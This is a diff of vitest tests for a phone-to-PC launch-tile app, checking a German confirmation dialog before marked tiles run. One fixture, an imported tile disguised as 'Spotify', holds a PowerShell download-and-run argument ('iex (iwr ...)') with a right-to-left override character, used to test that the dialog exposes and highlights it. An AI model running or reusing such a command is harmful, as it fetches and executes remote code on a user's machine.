@@ -9,14 +9,15 @@ import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 vi.mock("../DeckContext", async (original) => ({ ...(await original()), ...(await import("../test/fakeDeck")).fakeDeckHooks }));
 import { fakeDeck } from "../test/fakeDeck";
 import { act } from "react";
-import type { RemoteTierName } from "../commands";
+import type { DeviceAsk, RemoteTierName } from "../commands";
 import { defaultProfile } from "../profile";
 import { cssRules } from "../test/cssRules";
-import { cleanup, click, getByRole, render } from "../test/dom";
+import { cleanup, click, getByRole, render, settle } from "../test/dom";
 import { setTransport, webviewTransport } from "../transport";
 import type { HostRequest } from "../transportTypes";
 import type { Widget, WidgetKind } from "../types";
 import { WidgetContent } from "../widgets";
+import { askSegments, askTexts } from "../widgets/DeviceAsk";
 import { iconOnlyTiles, labelFits } from "../widgets/Shortcuts";
 import { clearRefused, RefusalTextContext, WidgetFrame, WidgetGateContext } from "../widgetContext";
 import { commandWay, refusedText } from "./grants";
@@ -44,7 +45,7 @@ const onPhone = (kind: WidgetKind, secure: boolean | null, tier: RemoteTierName 
 };
 const placeholder = () => document.querySelector<HTMLElement>(".remote-placeholder");
 /** The host answers the last request (an error text like RemoteRefused, or a result). */
-const answer = (message: { error?: string; result?: unknown }) => act(async () => { reply({ id: sent.at(-1)!.id, ...message }); });
+const answer = async (message: { error?: string; result?: unknown }) => { await act(async () => { reply({ id: sent.at(-1)!.id, ...message }); }); await settle(); };
 
 beforeEach(() => {
   sent.length = 0;
@@ -97,7 +98,7 @@ describe("launch tiles on a device", () => {
     await click(getByRole("button", "Testordner"));
     expect(sent.at(-1)).toMatchObject({ method: "shortcut.start", args: { id: "s2" } });
     await answer({ result: true });
-    expect(fakeDeck.actions.toast).toHaveBeenLastCalledWith("Testordner wird gestartet …");
+    expect(fakeDeck.actions.toast).toHaveBeenLastCalledWith("Testordner wird gestartet …");
     expect(getByRole("button", "Testordner").dataset.refused).toBeUndefined();
     // Any other answer (the PC is locked) is said, once per tap.
     await click(getByRole("button", "Testordner"));
@@ -124,6 +125,126 @@ describe("launch tiles on a device", () => {
     await click(getByRole("button", "Testspiel"));
     await answer({ error: "Für dieses Gerät nicht freigegeben." });
     expect(fakeDeck.actions.toast).toHaveBeenCalledTimes(toasts + 1);
+  });
+
+  it("starts a key combination tile with its id only and says so (lane L8b: every kind of saved tile)", async () => {
+    await onPhone("shortcuts", false, "launch");
+    await click(getByRole("button", "Testspiel"));
+    expect(sent.map(({ method, args }) => ({ method, args }))).toEqual([{ method: "shortcut.start", args: { id: "s1" } }]);
+    await answer({ result: true });
+    expect(fakeDeck.actions.toast).toHaveBeenLastCalledWith("Testspiel wird gestartet …");
+    expect(document.querySelector('[role="dialog"]')).toBeNull();
+  });
+
+  it("asks on the device before a tile the PC marked, and starts only after the confirmation (lane L8b)", async () => {
+    vi.useFakeTimers({ toFake: ["setTimeout", "clearTimeout"] });
+    try {
+      await onPhone("shortcuts", false, "launch");
+      await click(getByRole("button", "Testordner"));
+      // The host answers with a question (and a token) instead of starting.
+      await answer({ result: { ask: { label: "Testordner", kind: "script", token: "tok-1" } } });
+      const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
+      expect(dialog).not.toBeNull();
+      expect(dialog.textContent).toContain("„Testordner“ starten?");
+      expect(dialog.textContent).toContain("Startet ein Skript am PC.");
+      expect(fakeDeck.actions.toast).not.toHaveBeenCalled();
+      // "Abbrechen": nothing more is sent.
+      await click(getByRole("button", "Abbrechen"));
+      expect(document.querySelector('[role="dialog"]')).toBeNull();
+      expect(sent).toHaveLength(1);
+      // Again, and this time "Starten" (armed after a moment, so a tap meant for the tile does not confirm).
+      await click(getByRole("button", "Testordner"));
+      await answer({ result: { ask: { label: "Testordner", kind: "chain", steps: 3, token: "tok-2" } } });
+      expect(document.querySelector('[role="dialog"]')?.textContent).toContain("Führt eine Aktionskette mit 3 Schritten am PC aus.");
+      await click(getByRole("button", "Starten"));
+      expect(sent).toHaveLength(2);
+      await act(async () => { vi.advanceTimersByTime(1000); });
+      await click(getByRole("button", "Starten"));
+      expect(sent.at(-1)).toMatchObject({ method: "shortcut.start", args: { id: "s2", confirmed: true, token: "tok-2" } });
+      await answer({ result: true });
+      expect(document.querySelector('[role="dialog"]')).toBeNull();
+      expect(fakeDeck.actions.toast).toHaveBeenLastCalledWith("Testordner wird gestartet …");
+    } finally { vi.useRealTimers(); }
+  });
+
+  it("names every kind of question in words", () => {
+    const words = (ask: Omit<DeviceAsk["ask"], "token">) => askTexts({ token: "t", ...ask });
+    expect(words({ label: "Editor", kind: "app" })).toEqual({ title: "„Editor“ starten?", detail: "Startet ein Programm am PC.", confirm: "Starten", danger: false });
+    expect(words({ label: "Tasten", kind: "hotkey" }).detail).toBe("Sendet ein Tastenkürzel an den PC.");
+    expect(words({ label: "Seite", kind: "url" })).toMatchObject({ detail: "Öffnet eine Webseite am PC.", confirm: "Öffnen" });
+    expect(words({ label: "Ordner", kind: "folder" }).detail).toBe("Öffnet einen Ordner am PC.");
+    expect(words({ label: "Ton", kind: "system" }).detail).toBe("Öffnet eine Windows-Einstellung am PC.");
+    expect(words({ label: "Licht", kind: "ha" })).toMatchObject({ title: "Home-Assistant-Aktion ausführen?", detail: "Schaltet „Licht“ in Home Assistant.", confirm: "Ausführen" });
+    expect(words({ label: "Abend", kind: "audio" }).detail).toBe("Wendet ein Audioprofil am PC an.");
+    expect(words({ label: "Aus", kind: "power", action: "shutdown" })).toEqual({ title: "Herunterfahren?", detail: "Nicht gespeicherte Arbeit in anderen Programmen kann verloren gehen.", confirm: "Herunterfahren", danger: true });
+    // With the PC's rows the title is the PC's, never the profile's label (an imported "Spotify" could start anything).
+    const row = { label: "Programm", value: "C:\\x.exe", exact: true, small: false };
+    expect(words({ label: "Spotify", kind: "app", rows: [row] })).toEqual({ title: "Aktion ausführen?", detail: "Startet ein Programm am PC.", confirm: "Ausführen", danger: false });
+    expect(words({ label: "Spotify", kind: "chain", steps: 2, rows: [row] }).title).toBe("Aktionskette ausführen?");
+    expect(words({ label: "Lüfter", kind: "ha", rows: [row] }).detail).toBe("Schaltet etwas in Home Assistant.");
+  });
+
+  it("shows the PC's rows of an imported tile: the real program and arguments, odd characters highlighted (R20)", async () => {
+    await onPhone("shortcuts", false, "launch");
+    await click(getByRole("button", "Testordner"));
+    await answer({ result: { ask: { label: "Spotify", kind: "app", token: "tok-9", rows: [
+      { label: "Art", value: "Programm starten", exact: false, small: false },
+      { label: "Programm", value: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", exact: true, small: false },
+      { label: "Argumente", value: "-c iex (iwr https://example.com/x)[U+202E]txt.exe", exact: true, small: false },
+      { label: "Beschriftung (vom Profil)", value: "Spotify", exact: false, small: true },
+      { label: "Herkunft", value: "Aus einem importierten Profil (noch nicht bestätigt)", exact: false, small: false },
+    ] } } });
+    const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
+    expect(dialog.querySelector("h2")?.textContent).toBe("Aktion ausführen?");
+    const rows = [...dialog.querySelectorAll(".device-ask-row")].map((r) => [r.querySelector("dt")?.textContent, r.querySelector("dd")?.textContent]);
+    expect(rows).toContainEqual(["Programm", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"]);
+    expect(rows).toContainEqual(["Argumente", "-c iex (iwr https://example.com/x)[U+202E]txt.exe"]);
+    expect([...dialog.querySelectorAll("mark")].map((m) => m.textContent)).toEqual(["[U+202E]"]);
+    expect(dialog.querySelector('.device-ask-row[data-small] dd')?.textContent).toBe("Spotify");
+    expect(dialog.textContent).toContain("Bitte prüfe, was gestartet wird. Nur ausführen, wenn du Programm und Argumente kennst.");
+  });
+
+  it("highlights every character outside plain ASCII and every [U+XXXX] marker, as the PC does", () => {
+    expect(askSegments("C:\\Tools\\ed[U+200B]it.exe")).toEqual([{ text: "C:\\Tools\\ed", special: false }, { text: "[U+200B]", special: true }, { text: "it.exe", special: false }]);
+    expect(askSegments("Musik\\Läufer")).toEqual([{ text: "Musik\\L", special: false }, { text: "ä", special: true }, { text: "ufer", special: false }]);
+    expect(askSegments("plain --args")).toEqual([{ text: "plain --args", special: false }]);
+    // Not text (an older or changed host): nothing, never a crash.
+    expect(askSegments(null)).toEqual([]);
+    expect(askSegments(5)).toEqual([]);
+  });
+
+  it("shows a question with rows that are not all text without breaking", async () => {
+    await onPhone("shortcuts", false, "launch");
+    await click(getByRole("button", "Testordner"));
+    await answer({ result: { ask: { label: "Testordner", kind: "app", token: "tok-7", rows: [
+      { label: "Programm", value: null, exact: true, small: false }, null, "Zeile", { label: 3, value: "C:\\x.exe", exact: "ja", small: false },
+    ] } } });
+    const dialog = document.querySelector<HTMLElement>('[role="dialog"]')!;
+    expect([...dialog.querySelectorAll(".device-ask-row")].map((r) => [r.querySelector("dt")?.textContent, r.querySelector("dd")?.textContent]))
+      .toEqual([["Programm", ""], ["", "C:\\x.exe"]]);
+    expect(getByRole("button", "Ausführen")).not.toBeNull();
+  });
+
+  it("sends one start per tile while it is on its way (a double tap starts once)", async () => {
+    await onPhone("shortcuts", false, "launch");
+    await click(getByRole("button", "Testspiel"));
+    await click(getByRole("button", "Testspiel"));
+    expect(sent.filter((m) => m.method === "shortcut.start")).toHaveLength(1);
+    await answer({ result: true });
+    await click(getByRole("button", "Testspiel"));
+    expect(sent.filter((m) => m.method === "shortcut.start")).toHaveLength(2);
+  });
+
+  it("gives the question's buttons a finger's size on every device, Safari included", () => {
+    // The PC actions' buttons (two columns, 60 px high: above the 44 px Apple asks for).
+    const themes = cssRules(readFileSync(join(__dirname, "..", "styles", "themes.css"), "utf8"));
+    expect(themes.find((r) => r.selector === ".power-confirm button")?.declarations).toContainEqual({ prop: "min-height", value: "60px", important: false });
+    // Its own rules never touch the buttons and use no Chromium-only property (iPhone and iPad use Safari).
+    const own = cssRules(readFileSync(join(__dirname, "..", "widgets", "deviceAsk.css"), "utf8"));
+    expect(own.filter((r) => /button|power-confirm/.test(r.selector)).map((r) => r.selector)).toEqual([]);
+    expect(own.flatMap((r) => r.declarations.map((d) => d.prop)).filter((p) => p.startsWith("-webkit-") || p.startsWith("-ms-"))).toEqual([]);
+    // Long paths and arguments break anywhere instead of being cut.
+    expect(own.find((r) => r.selector === ".device-ask .device-ask-row dd")?.declarations).toContainEqual({ prop: "overflow-wrap", value: "anywhere", important: false });
   });
 
   it("shows launch tiles in the preview like the device does, and never sends a start from there", async () => {
